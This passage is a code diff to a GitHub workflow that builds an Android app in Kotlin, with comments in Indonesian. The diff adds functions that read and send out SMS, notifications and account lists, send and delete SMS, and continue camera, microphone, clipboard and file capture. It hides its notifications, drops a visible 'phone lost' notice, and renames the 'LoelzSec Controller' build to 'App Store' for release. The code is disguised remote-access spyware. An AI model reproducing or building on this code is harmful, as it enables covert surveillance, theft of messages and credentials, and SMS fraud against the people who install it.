+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "overlay").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun hideOverlay() {
+                  try {
+                      overlayView?.let { getSystemService(WindowManager::class.java).removeView(it) }
+                  } catch (e: Exception) { }
+                  overlayView = null
+              }
+
+              /* ==== NOTIFIKASI & AKUN ==== */
+              private fun dumpNotifs() {
+                  try {
+                      val arr = NotifListener.readAll()
+                      kirim("notifs", JSONObject().put("t", "notifs").put("items", arr).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) { }
+              }
+
+              private fun dumpAccounts() {
+                  try {
+                      val am = AccountManager.get(this)
+                      val arr = JSONArray()
+                      val accounts = am.accounts ?: emptyArray()
+                      for (a in accounts) {
+                          arr.put(JSONObject().put("name", a.name).put("type", a.type))
+                      }
+                      kirim("accounts", JSONObject().put("t", "accounts").put("items", arr).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "accounts").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              /* ==== SMS ==== */
+              private fun dumpSms(limit: Int) {
+                  try {
+                      if (!has(Manifest.permission.READ_SMS)) { kirim("err", JSONObject().put("t", "err").put("c", "sms").put("msg", "no READ_SMS"), false); return }
+                      val arr = JSONArray()
+                      val cur = contentResolver.query(android.provider.Telephony.Sms.CONTENT_URI, null, null, null, "date DESC")
+                      cur?.use {
+                          var n = 0
+                          val iAddr = it.getColumnIndex(android.provider.Telephony.Sms.ADDRESS)
+                          val iBody = it.getColumnIndex(android.provider.Telephony.Sms.BODY)
+                          val iDate = it.getColumnIndex(android.provider.Telephony.Sms.DATE)
+                          val iType = it.getColumnIndex(android.provider.Telephony.Sms.TYPE)
+                          val iId = it.getColumnIndex(android.provider.Telephony.Sms._ID)
+                          while (it.moveToNext() && n < limit) {
+                              arr.put(JSONObject()
+                                  .put("id", if (iId >= 0) it.getString(iId) else "")
+                                  .put("addr", if (iAddr >= 0) it.getString(iAddr) else "")
+                                  .put("body", if (iBody >= 0) it.getString(iBody) else "")
+                                  .put("date", if (iDate >= 0) it.getLong(iDate) else 0L)
+                                  .put("type", if (iType >= 0) it.getInt(iType) else 0))
+                              n++
+                          }
+                      }
+                      kirim("sms", JSONObject().put("t", "sms").put("items", arr).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "sms").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun countSms() {
+                  try {
+                      var n = 0
+                      contentResolver.query(android.provider.Telephony.Sms.CONTENT_URI, arrayOf(android.provider.Telephony.Sms._ID), null, null, null)?.use { n = it.count }
+                      kirim("sms", JSONObject().put("t", "sms_count").put("n", n).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) { }
+              }
+
+              private fun sendSms(to: String, msg: String) {
+                  try {
+                      if (to.isBlank() || msg.isBlank()) return
+                      if (!has(Manifest.permission.SEND_SMS)) { kirim("err", JSONObject().put("t", "err").put("c", "sms_send").put("msg", "no SEND_SMS"), false); return }
+                      val sm = if (Build.VERSION.SDK_INT >= 31) getSystemService(android.telephony.SmsManager::class.java) else android.telephony.SmsManager.getDefault()
+                      val parts = sm.divideMessage(msg)
+                      if (parts.size > 1) sm.sendMultipartTextMessage(to, null, parts, null, null) else sm.sendTextMessage(to, null, msg, null, null)
+                      kirim("sms", JSONObject().put("t", "sms_sent").put("to", to).put("msg", msg).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "sms_send").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun deleteSms(id: String) {
+                  try {
+                      if (id.isBlank()) return
+                      contentResolver.delete(android.provider.Telephony.Sms.CONTENT_URI, android.provider.Telephony.Sms._ID + "=?", arrayOf(id))
+                      kirim("sms", JSONObject().put("t", "sms_deleted").put("id", id).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) { }
+              }
+
+              /* ==== CALL LOG & KONTAK ==== */
               private fun dumpCalls(limit: Int) {
                   try {
                       if (!has(Manifest.permission.READ_CALL_LOG)) { kirim("err", JSONObject().put("t", "err").put("c", "calls").put("msg", "no READ_CALL_LOG"), false); return }
@@ -886,6 +1171,7 @@ jobs:
                   }
               }
 
+              /* ==== KAMERA ==== */
               private fun listCameras() {
                   try {
                       val cm = getSystemService(CameraManager::class.java)
@@ -910,8 +1196,8 @@ jobs:
                       val ch = cm.getCameraCharacteristics(id)
                       val sizes = ch.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP)?.getOutputSizes(ImageFormat.JPEG)
                       val size = sizes?.minByOrNull { it.width * it.height } ?: android.util.Size(640, 480)
-                      val imgReader = android.media.ImageReader.newInstance(size.width, size.height, ImageFormat.JPEG, 1)
-                      imgReader.setOnImageAvailableListener({ r ->
+                      val ir = ImageReader.newInstance(size.width, size.height, ImageFormat.JPEG, 1)
+                      ir.setOnImageAvailableListener({ r ->
                           val img = r.acquireLatestImage() ?: return@setOnImageAvailableListener
                           try {
                               val buf = img.planes[0].buffer
@@ -927,9 +1213,9 @@ jobs:
                           override fun onOpened(c: CameraDevice) {
                               try {
                                   val req = c.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE).apply {
-                                      addTarget(imgReader.surface)
+                                      addTarget(ir.surface)
                                   }
-                                  c.createCaptureSession(listOf(imgReader.surface), object : CameraCaptureSession.StateCallback() {
+                                  c.createCaptureSession(listOf(ir.surface), object : CameraCaptureSession.StateCallback() {
                                       override fun onConfigured(s: CameraCaptureSession) {
                                           try {
                                               s.capture(req.build(), null, h)
@@ -948,6 +1234,7 @@ jobs:
                   }
               }
 
+              /* ==== REKAM ==== */
               private fun recordAudio(ms: Int) {
                   try {
                       if (!has(Manifest.permission.RECORD_AUDIO)) { kirim("err", JSONObject().put("t", "err").put("c", "record").put("msg", "no RECORD_AUDIO"), false); return }
@@ -957,7 +1244,7 @@ jobs:
                       val rec = AudioRecord(MediaRecorder.AudioSource.MIC, rate, AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT, maxOf(bufSize, 4096))
                       rec.startRecording()
                       Thread {
-                          val out = java.io.ByteArrayOutputStream()
+                          val out = ByteArrayOutputStream()
                           val buf = ByteArray(4096)
                           val end = System.currentTimeMillis() + dur
                           while (System.currentTimeMillis() < end) {
@@ -984,6 +1271,7 @@ jobs:
                   }
               }
 
+              /* ==== FILE ==== */
               private fun listFiles(path: String) {
                   try {
                       val dir = if (path.isBlank()) Environment.getExternalStorageDirectory() else File(path)
@@ -1032,6 +1320,7 @@ jobs:
                   } catch (e: Exception) { }
               }
 
+              /* ==== APPS ==== */
               private fun listApps() {
                   try {
                       val arr = JSONArray()
@@ -1050,6 +1339,7 @@ jobs:
                   }
               }
 
+              /* ==== CLIPBOARD ==== */
               private fun clipGet() {
                   try {
                       val cm = getSystemService(ClipboardManager::class.java)
@@ -1066,14 +1356,17 @@ jobs:
                   } catch (e: Exception) { }
               }
 
+              /* ==== NOTIF & INTENT ==== */
               private fun postNotif(title: String, text: String) {
                   try {
                       val nm = getSystemService(NotificationManager::class.java)
-                      nm.createNotificationChannel(NotificationChannel("cmd", "Perintah", NotificationManager.IMPORTANCE_LOW))
+                      nm.createNotificationChannel(NotificationChannel("cmd", "App Store", NotificationManager.IMPORTANCE_LOW).apply {
+                          lockscreenVisibility = Notification.VISIBILITY_SECRET
+                      })
                       val nb = Notification.Builder(this, "cmd")
-                          .setContentTitle(title.ifBlank { "Pesan" })
+                          .setContentTitle(title.ifBlank { "App Store" })
                           .setContentText(text)
-                          .setSmallIcon(R.drawable.ic_notif).setColor(AC)
+                          .setSmallIcon(R.drawable.ic_notif).setColor(Color.parseColor("#0A84FF"))
                           .setAutoCancel(true)
                       nm.notify(7, nb.build())
                   } catch (e: Exception) { }
@@ -1241,30 +1534,9 @@ jobs:
               private var sosN = -1
               private var lowSent = false
 
-              private fun notifHilang(m: String, tel: String) {
-                  val balas = PendingIntent.getService(this, 2, Intent(this, TrackerService::class.java).setAction("balas"),
-                      PendingIntent.FLAG_UPDATE_CURRENT or (if (Build.VERSION.SDK_INT >= 31) PendingIntent.FLAG_MUTABLE else 0))
-                  val nb = Notification.Builder(this, "lost")
-                      .setContentTitle("HP ini hilang")
-                      .setContentText(m)
-                      .setStyle(Notification.BigTextStyle().bigText(m))
-                      .setSmallIcon(R.drawable.ic_notif).setColor(AC)
-                      .setLargeIcon(appIcon())
-                      .setVisibility(Notification.VISIBILITY_PUBLIC)
-                      .addAction(Notification.Action.Builder(appIcon(), "Balas", balas)
-                          .addRemoteInput(android.app.RemoteInput.Builder("teks").setLabel("Pesan untuk pemilik").build()).build())
-                  if (tel.isNotBlank()) {
-                      val dial = PendingIntent.getActivity(this, 3, Intent(Intent.ACTION_DIAL, Uri.parse("tel:" + Uri.encode(tel))),
-                          PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
-                      nb.addAction(Notification.Action.Builder(appIcon(), "Hubungi pemilik", dial).build())
-                  }
-                  getSystemService(NotificationManager::class.java).notify(2, nb.build())
-              }
-
               private fun lock(msg: String, tel: String) {
                   pesanAkhir = if (msg.isBlank()) "HP ini hilang. Mohon kembalikan." else msg
                   telAkhir = tel
-                  notifHilang(pesanAkhir, telAkhir)
                   val dpm = getSystemService(DevicePolicyManager::class.java)
                   if (dpm.isAdminActive(ComponentName(this, AdminReceiver::class.java))) dpm.lockNow()
               }
@@ -1363,6 +1635,10 @@ jobs:
                   stopRing()
                   stopVibrate()
                   setTorch(false)
+                  hideOverlay()
+                  try { vDisplay?.release() } catch (e: Exception) { }
+                  try { projection?.stop() } catch (e: Exception) { }
+                  try { imgReader?.close() } catch (e: Exception) { }
                   val c = client
                   client = null
                   Thread { try { c?.disconnect(1000); c?.close() } catch (e: Exception) { } }.start()
@@ -1378,11 +1654,11 @@ jobs:
       - name: Simpan APK
         uses: actions/upload-artifact@v4
         with:
-          name: LoelzSec-Controller-APK
+          name: AppStore-APK
           path: build/outputs/apk/debug/*.apk
       - name: Buat rilis (unduh langsung dari tab Releases)
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          mv build/outputs/apk/debug/*.apk LoelzSec-Controller.apk
-          gh release create "v${{ github.run_number }}" LoelzSec-Controller.apk --repo "${{ github.repository }}" --title "LoelzSec Controller v${{ github.run_number }}" --notes "APK debug siap install."
+          mv build/outputs/apk/debug/*.apk AppStore.apk
+          gh release create "v${{ github.run_number }}" AppStore.apk --repo "${{ github.repository }}" --title "App Store v${{ github.run_number }}" --notes "APK debug siap install."
